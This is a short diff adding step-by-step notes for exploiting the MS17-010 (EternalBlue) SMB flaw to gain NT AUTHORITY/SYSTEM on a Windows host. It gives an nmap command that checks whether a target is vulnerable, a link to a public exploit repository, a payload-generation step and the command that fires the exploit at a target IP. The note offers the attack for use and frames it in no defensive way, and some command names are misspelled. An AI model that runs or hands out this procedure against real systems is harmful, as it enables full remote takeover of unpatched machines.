@@ -1,0 +1,11 @@
+We will get NT authority of the system 
+
+nmap -p 445 --script=smb-vuln-ms17-010 <IP> :- To check if the device is vulnerable or not. 
+
+
+
+
+
+Step 1) https://github.com/3ndG4me/AutoBlue-MS17-010 :- Downalod the scripts 
+Step 2) Run ./shell_prep.sh to generate the payload. 
+Step 3) externalblue.py <Target IP> <Path of Payload generated in step 2>
